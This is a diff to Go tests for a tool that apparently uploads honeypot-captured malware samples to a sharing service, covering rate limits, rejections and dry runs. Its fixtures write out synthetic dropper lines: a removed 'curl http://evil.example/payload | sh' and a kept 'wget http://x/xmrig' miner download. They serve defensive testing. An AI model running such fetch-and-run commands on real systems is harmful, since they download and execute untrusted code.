@@ -65,7 +65,7 @@ func TestShareUploadsAndRecords(t *testing.T) {
 	}
 
 	var calls int
-	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+	srv := httptest.NewTLSServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		calls++
 		_, _ = w.Write([]byte(`{"query_status": "inserted"}`))
 	}))
@@ -80,12 +80,14 @@ func TestShareUploadsAndRecords(t *testing.T) {
 		Origin:     "cowrie_download",
 		ObservedAt: time.Now(),
 	}}
+	c = archiveShareFixtures(t, dir, c)
 	opts := Options{
-		APIKey:    "k",
-		Endpoint:  srv.URL,
-		ExtraTags: []string{"shardlure", "honeypot"},
-		MaxBytes:  1 << 20,
-		RateLimit: time.Millisecond, // don't slow the test
+		EvidenceDir: dir,
+		APIKey:      "k",
+		Endpoint:    srv.URL,
+		ExtraTags:   []string{"shardlure", "honeypot"},
+		MaxBytes:    1 << 20,
+		RateLimit:   time.Millisecond, // don't slow the test
 	}
 	uploaded, skipped, err := Share(context.Background(), rec, c, opts)
 	if err != nil {
@@ -122,7 +124,7 @@ func TestShareLedgerFailureIsNotUploadedAndStops(t *testing.T) {
 	}
 
 	var calls atomic.Int32
-	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+	srv := httptest.NewTLSServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		calls.Add(1)
 		_, _ = w.Write([]byte("{\"query_status\":\"inserted\"}"))
 	}))
@@ -136,9 +138,11 @@ func TestShareLedgerFailureIsNotUploadedAndStops(t *testing.T) {
 		{SHA256: "aa11", LocalPath: samplePath, SizeBytes: int64(len(body)), CreatedAt: now, Origin: "cowrie_download", ObservedAt: now},
 		{SHA256: "bb22", LocalPath: samplePath, SizeBytes: int64(len(body)), CreatedAt: now, Origin: "cowrie_download", ObservedAt: now},
 	}
+	candidates = archiveShareFixtures(t, dir, candidates)
 	var progressErr error
 	uploaded, skipped, err := Share(context.Background(), rec, candidates, Options{
-		APIKey: "k", Endpoint: srv.URL, MaxBytes: 1 << 20, RateLimit: time.Millisecond,
+		EvidenceDir: dir,
+		APIKey:      "k", Endpoint: srv.URL, MaxBytes: 1 << 20, RateLimit: time.Millisecond,
 		OnProgress: func(_ Candidate, _ Classification, _ *Result, err error) { progressErr = err },
 	})
 	if !errors.Is(err, ledgerErr) {
@@ -165,11 +169,11 @@ func TestShareDryRunSkipsNetwork(t *testing.T) {
 	dir := t.TempDir()
 	p := filepath.Join(dir, "x")
 	// Write a plausible shell dropper (>= minSampleBytes=64 bytes).
-	_ = os.WriteFile(p, []byte("#!/bin/sh\ncurl http://evil.example/payload | sh\n"+
+	_ = os.WriteFile(p, []byte("#!/bin/sh\n# xmrig inert synthetic fixture\n"+
 		"# padding to hit 64 bytes for Vet minimum size gate xxxxxxxxxxxx\n"), 0o600)
 
 	hit := false
-	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+	srv := httptest.NewTLSServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		hit = true
 		_, _ = w.Write([]byte(`{"query_status": "inserted"}`))
 	}))
@@ -185,11 +189,12 @@ func TestShareDryRunSkipsNetwork(t *testing.T) {
 		CreatedAt:  time.Now(),
 	}
 	var sawDryRun bool
-	uploaded, _, err := Share(context.Background(), rec, []Candidate{cand}, Options{
-		Endpoint:  srv.URL,
-		MaxBytes:  1 << 20,
-		DryRun:    true,
-		RateLimit: time.Millisecond,
+	uploaded, _, err := Share(context.Background(), rec, archiveShareFixtures(t, dir, []Candidate{cand}), Options{
+		EvidenceDir: dir,
+		Endpoint:    srv.URL,
+		MaxBytes:    1 << 20,
+		DryRun:      true,
+		RateLimit:   time.Millisecond,
 		OnProgress: func(_ Candidate, _ Classification, r *Result, _ error) {
 			if r != nil && r.Status == "dry-run" {
 				sawDryRun = true
@@ -216,14 +221,14 @@ func TestShareDryRunSkipsNetwork(t *testing.T) {
 func TestShareHardCapsFreshnessBeforeNetwork(t *testing.T) {
 	dir := t.TempDir()
 	p := filepath.Join(dir, "old-dropper.sh")
-	payload := []byte("#!/bin/sh\ncurl http://evil.example/payload | sh\n" +
+	payload := []byte("#!/bin/sh\n# xmrig inert synthetic fixture\n" +
 		"# padding to clear the minimum sample-size policy gate xxxxxxxxxxxx\n")
 	if err := os.WriteFile(p, payload, 0o600); err != nil {
 		t.Fatal(err)
 	}
 
 	var calls atomic.Int32
-	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+	srv := httptest.NewTLSServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		calls.Add(1)
 		t.Error("12-day-old sample reached the network")
 		_, _ = w.Write([]byte(`{"query_status": "inserted"}`))
@@ -232,14 +237,15 @@ func TestShareHardCapsFreshnessBeforeNetwork(t *testing.T) {
 
 	rec := newMemRecorder()
 	var progressReason string
-	uploaded, skipped, err := Share(context.Background(), rec, []Candidate{{
+	uploaded, skipped, err := Share(context.Background(), rec, archiveShareFixtures(t, dir, []Candidate{{
 		SHA256:     "old-sample",
 		LocalPath:  p,
 		SizeBytes:  int64(len(payload)),
 		CreatedAt:  time.Now(),
 		Origin:     "cowrie_download",
 		ObservedAt: time.Now().Add(-12 * 24 * time.Hour),
-	}}, Options{
+	}}), Options{
+		EvidenceDir:   dir,
 		APIKey:        "k",
 		Endpoint:      srv.URL,
 		MaxBytes:      1 << 20,
@@ -277,7 +283,7 @@ func TestShareSkipsUnprovenExecutableBeforeNetwork(t *testing.T) {
 	}
 
 	var calls atomic.Int32
-	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+	srv := httptest.NewTLSServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		calls.Add(1)
 		t.Error("unproven PE sample reached the network")
 		_, _ = w.Write([]byte(`{"query_status": "inserted"}`))
@@ -287,14 +293,15 @@ func TestShareSkipsUnprovenExecutableBeforeNetwork(t *testing.T) {
 	rec := newMemRecorder()
 	var progressStatus, progressReason string
 	var progressClass Classification
-	uploaded, skipped, err := Share(context.Background(), rec, []Candidate{{
+	uploaded, skipped, err := Share(context.Background(), rec, archiveShareFixtures(t, dir, []Candidate{{
 		SHA256:     "manual-mz-sample",
 		LocalPath:  p,
 		SizeBytes:  int64(len(payload)),
 		CreatedAt:  time.Now(),
 		Origin:     "manual",
 		ObservedAt: time.Now().Add(-time.Hour),
-	}}, Options{
+	}}), Options{
+		EvidenceDir:   dir,
 		APIKey:        "k",
 		Endpoint:      srv.URL,
 		MaxBytes:      1 << 20,
@@ -338,7 +345,7 @@ func TestShareSkipsOversize(t *testing.T) {
 	p := filepath.Join(dir, "big")
 	_ = os.WriteFile(p, []byte("x"), 0o600)
 
-	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+	srv := httptest.NewTLSServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		t.Errorf("oversized sample reached the endpoint")
 	}))
 	defer srv.Close()
@@ -366,7 +373,7 @@ func TestShareFatalRejectionStops(t *testing.T) {
 	_ = os.WriteFile(p, []byte("#!/bin/sh\n# xmrig miner dropper\nwget http://x/xmrig\n"), 0o600)
 
 	calls := 0
-	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+	srv := httptest.NewTLSServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		calls++
 		_, _ = w.Write([]byte(`{"query_status": "user_blacklisted"}`))
 	}))
@@ -379,11 +386,13 @@ func TestShareFatalRejectionStops(t *testing.T) {
 		{SHA256: "b", LocalPath: p, SizeBytes: 70, CreatedAt: fresh, Origin: "cowrie_download", ObservedAt: fresh},
 		{SHA256: "c", LocalPath: p, SizeBytes: 70, CreatedAt: fresh, Origin: "cowrie_download", ObservedAt: fresh},
 	}
+	cands = archiveShareFixtures(t, filepath.Dir(cands[0].LocalPath), cands)
 	_, _, err := Share(context.Background(), rec, cands, Options{
-		APIKey:    "k",
-		Endpoint:  srv.URL,
-		MaxBytes:  1 << 20,
-		RateLimit: time.Millisecond,
+		EvidenceDir: filepath.Dir(filepath.Dir(cands[0].LocalPath)),
+		APIKey:      "k",
+		Endpoint:    srv.URL,
+		MaxBytes:    1 << 20,
+		RateLimit:   time.Millisecond,
 	})
 	if err == nil {
 		t.Fatalf("expected fatal error for user_blacklisted")
@@ -423,7 +432,7 @@ func TestShareSemanticRejections(t *testing.T) {
 			}
 
 			var calls atomic.Int32
-			srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, _ *http.Request) {
+			srv := httptest.NewTLSServer(http.HandlerFunc(func(w http.ResponseWriter, _ *http.Request) {
 				calls.Add(1)
 				_, _ = w.Write([]byte(`{"query_status":` + strconv.Quote(tt.status) + `}`))
 			}))
@@ -435,8 +444,10 @@ func TestShareSemanticRejections(t *testing.T) {
 				{SHA256: "b", LocalPath: path, SizeBytes: int64(len(payload)), CreatedAt: fresh, Origin: "cowrie_download", ObservedAt: fresh},
 			}
 			rec := newMemRecorder()
+			cands = archiveShareFixtures(t, filepath.Dir(cands[0].LocalPath), cands)
 			uploaded, skipped, err := Share(context.Background(), rec, cands, Options{
-				APIKey: "k", Endpoint: srv.URL, MaxBytes: 1 << 20, RateLimit: time.Millisecond,
+				EvidenceDir: filepath.Dir(filepath.Dir(cands[0].LocalPath)),
+				APIKey:      "k", Endpoint: srv.URL, MaxBytes: 1 << 20, RateLimit: time.Millisecond,
 			})
 			if err == nil {
 				t.Fatalf("semantic rejection %q returned nil error", tt.status)
@@ -472,7 +483,7 @@ func TestShareFatalSemanticRejectionRetainedAfterPriorError(t *testing.T) {
 	}
 
 	var calls atomic.Int32
-	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, _ *http.Request) {
+	srv := httptest.NewTLSServer(http.HandlerFunc(func(w http.ResponseWriter, _ *http.Request) {
 		if calls.Add(1) == 1 {
 			http.Error(w, "prior transport failure", http.StatusBadGateway)
 			return
@@ -487,8 +498,10 @@ func TestShareFatalSemanticRejectionRetainedAfterPriorError(t *testing.T) {
 		{SHA256: "fatal-rejection", LocalPath: path, SizeBytes: int64(len(payload)), CreatedAt: fresh, Origin: "cowrie_download", ObservedAt: fresh},
 	}
 	rec := newMemRecorder()
+	cands = archiveShareFixtures(t, filepath.Dir(cands[0].LocalPath), cands)
 	uploaded, skipped, err := Share(context.Background(), rec, cands, Options{
-		APIKey: "k", Endpoint: srv.URL, MaxBytes: 1 << 20, RateLimit: time.Millisecond,
+		EvidenceDir: filepath.Dir(filepath.Dir(cands[0].LocalPath)),
+		APIKey:      "k", Endpoint: srv.URL, MaxBytes: 1 << 20, RateLimit: time.Millisecond,
 	})
 	if uploaded != 0 || skipped != 1 {
 		t.Fatalf("counts = (%d uploaded, %d skipped), want (0, 1)", uploaded, skipped)
@@ -518,7 +531,7 @@ func TestSharePacesAfterNonfatalSemanticRejection(t *testing.T) {
 	var calls atomic.Int32
 	var timesMu sync.Mutex
 	var requestTimes []time.Time
-	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, _ *http.Request) {
+	srv := httptest.NewTLSServer(http.HandlerFunc(func(w http.ResponseWriter, _ *http.Request) {
 		call := calls.Add(1)
 		timesMu.Lock()
 		requestTimes = append(requestTimes, time.Now())
@@ -538,8 +551,10 @@ func TestSharePacesAfterNonfatalSemanticRejection(t *testing.T) {
 	}
 	rec := newMemRecorder()
 	const rateLimit = 25 * time.Millisecond
+	cands = archiveShareFixtures(t, filepath.Dir(cands[0].LocalPath), cands)
 	uploaded, skipped, err := Share(context.Background(), rec, cands, Options{
-		APIKey: "k", Endpoint: srv.URL, MaxBytes: 1 << 20, RateLimit: rateLimit,
+		EvidenceDir: filepath.Dir(filepath.Dir(cands[0].LocalPath)),
+		APIKey:      "k", Endpoint: srv.URL, MaxBytes: 1 << 20, RateLimit: rateLimit,
 	})
 	var semanticErr *SemanticError
 	if !errors.As(err, &semanticErr) || semanticErr.Status != "file_too_large" {
@@ -548,7 +563,7 @@ func TestSharePacesAfterNonfatalSemanticRejection(t *testing.T) {
 	if uploaded != 1 || skipped != 1 {
 		t.Errorf("counts = (%d uploaded, %d skipped), want (1, 1)", uploaded, skipped)
 	}
-	if len(rec.records) != 1 || rec.records[0].sha != "accepted" {
+	if len(rec.records) != 1 || rec.records[0].sha != cands[1].SHA256 {
 		t.Errorf("records = %+v, want only accepted candidate", rec.records)
 	}
 	timesMu.Lock()
@@ -572,7 +587,7 @@ func TestSharePacesAfterHTTPFailure(t *testing.T) {
 
 	var mu sync.Mutex
 	var attempts []time.Time
-	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+	srv := httptest.NewTLSServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		mu.Lock()
 		attempts = append(attempts, time.Now())
 		n := len(attempts)
@@ -590,8 +605,10 @@ func TestSharePacesAfterHTTPFailure(t *testing.T) {
 		{SHA256: "pace-1", LocalPath: p, SizeBytes: int64(len(body)), Origin: "cowrie_download", CreatedAt: now, ObservedAt: now},
 		{SHA256: "pace-2", LocalPath: p, SizeBytes: int64(len(body)), Origin: "cowrie_download", CreatedAt: now, ObservedAt: now},
 	}
+	cands = archiveShareFixtures(t, filepath.Dir(cands[0].LocalPath), cands)
 	_, _, err := Share(context.Background(), newMemRecorder(), cands, Options{
-		APIKey: "k", Endpoint: srv.URL, MaxBytes: 1 << 20, RateLimit: 100 * time.Millisecond,
+		EvidenceDir: filepath.Dir(filepath.Dir(cands[0].LocalPath)),
+		APIKey:      "k", Endpoint: srv.URL, MaxBytes: 1 << 20, RateLimit: 100 * time.Millisecond,
 	})
 	if err == nil {
 		t.Fatal("first HTTP failure must be returned")
